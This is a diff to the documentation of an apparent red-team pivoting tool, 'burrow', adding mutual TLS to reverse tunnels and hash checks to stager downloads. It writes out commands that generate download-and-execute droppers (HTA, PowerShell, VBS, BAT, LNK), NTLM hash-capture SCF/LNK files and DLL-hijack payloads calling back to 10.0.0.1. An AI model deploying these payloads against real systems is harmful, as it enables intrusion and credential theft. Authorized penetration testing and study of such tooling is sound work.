@@ -518,17 +518,23 @@ Webshells contain no identifying comments or tool-specific strings. The key is e
 **Best for:** When the target can't accept inbound connections, but can connect outbound to you
 **Inspired by:** [chisel](https://github.com/jpillora/chisel) reverse tunnel architecture, [ngrok](https://ngrok.com) — easy reverse tunnel concept
 
-The reverse tunnel agent connects out to your controller address, and the controller forwards connections to a local target. Uses exponential backoff for reconnection and keepalive heartbeats to detect dead connections.
+The reverse tunnel agent connects out to your controller address, and the controller forwards connections to a local target. The control channel requires TLS 1.2 or newer with mutual authentication: the controller verifies the connector's CA chain and full certificate fingerprint, while the connector pins the controller's full certificate fingerprint. Uses exponential backoff for reconnection and keepalive heartbeats to detect dead connections.
 
 ```bash
-# On the controller host
-burrow tunnel reverse --listen 0.0.0.0:8443 --expose 127.0.0.1:2222
+# On the controller host: trust the connector CA and pin its certificate
+burrow tunnel reverse --listen 0.0.0.0:8443 --expose 127.0.0.1:2222 \
+  --cert server.pem --key server-key.pem --client-ca ca.pem \
+  --client-fp FULL_CONNECTOR_SHA256_FINGERPRINT
 
-# On the remote host (connects outbound to the controller)
-burrow tunnel reverse -c controller.example.com:8443 -r 127.0.0.1:22
+# On the remote host: present the client certificate and pin the controller
+burrow tunnel reverse -c controller.example.com:8443 -r 127.0.0.1:22 \
+  --client-cert agent.pem --client-key agent-key.pem \
+  --fp FULL_CONTROLLER_SHA256_FINGERPRINT
 
 # With reconnection limits
-burrow tunnel reverse -c controller.example.com:8443 -r 127.0.0.1:3389 --max-retries 20
+burrow tunnel reverse -c controller.example.com:8443 -r 127.0.0.1:3389 \
+  --client-cert agent.pem --client-key agent-key.pem \
+  --fp FULL_CONTROLLER_SHA256_FINGERPRINT --max-retries 20
 ```
 
 ---
@@ -642,17 +648,17 @@ Network segmentation. Your first agent is in the DMZ, but the domain controller 
 Before any pivoting method works, you need the agent on the target. `burrow generate payload` creates deployment payloads that download and execute the stager.
 
 ```bash
-# HTA dropper — download stager via mshta.exe
-burrow generate payload --type hta --server 10.0.0.1:11601 --fp AB:CD:EF -o payload.hta
+# HTA dropper — download via HTTPS and verify the trusted local stager's SHA-256
+burrow generate payload --type hta --server 10.0.0.1:11601 --stager build/stager-windows-amd64.exe --fp AB:CD:EF -o payload.hta
 
 # PowerShell in-memory dropper (no file written to disk)
-burrow generate payload --type ps1 --server 10.0.0.1:11601 --fp AB:CD:EF -o payload.ps1
+burrow generate payload --type ps1 --server 10.0.0.1:11601 --stager build/stager-windows-amd64.exe --fp AB:CD:EF -o payload.ps1
 
 # VBScript dropper
-burrow generate payload --type vbs --server 10.0.0.1:11601 -o payload.vbs
+burrow generate payload --type vbs --server 10.0.0.1:11601 --stager build/stager-windows-amd64.exe -o payload.vbs
 
 # Batch script
-burrow generate payload --type bat --server 10.0.0.1:11601 -o payload.bat
+burrow generate payload --type bat --server 10.0.0.1:11601 --stager build/stager-windows-amd64.exe -o payload.bat
 
 # SCF file — NTLM hash capture when browsed in Explorer (no stager, just hash capture)
 burrow generate payload --type scf --callback 10.0.0.1 -o capture.scf
@@ -661,10 +667,7 @@ burrow generate payload --type scf --callback 10.0.0.1 -o capture.scf
 burrow generate payload --type lnk --callback 10.0.0.1 -o Documents.lnk
 
 # LNK — execution + hash capture combined
-burrow generate payload --type lnk --server 10.0.0.1:11601 --callback 10.0.0.1 -o Documents.lnk
-
-# DLL hijack — drop in app directory renamed to e.g. version.dll
-burrow generate payload --type dll --server 10.0.0.1:11601 --dll-name version.dll -o version.dll
+burrow generate payload --type lnk --server 10.0.0.1:11601 --stager build/stager-windows-amd64.exe --callback 10.0.0.1 -o Documents.lnk
 
 # DLL hijack — embedded stager (no HTTP server needed)
 burrow generate payload --type dll --embed build/stager-windows-amd64.exe --dll-name version.dll -o version.dll
@@ -679,6 +682,9 @@ Key flags:
 - `--type` — payload format (required)
 - `--server` — agent callback address (`host:port`)
 - `--fp` — server TLS fingerprint
+- `--download-sha256` — expected SHA-256 for a downloaded stager
+- `--stager` — trusted local stager used to compute `--download-sha256`
+- `--allow-insecure-download` — explicitly allow HTTP while retaining SHA-256 verification
 - `--embed` — path to stager binary to embed (no download needed)
 - `--callback` — IP for NTLM hash capture (SCF/LNK only)
 - `--dll-name` — output DLL filename for DLL hijack payloads
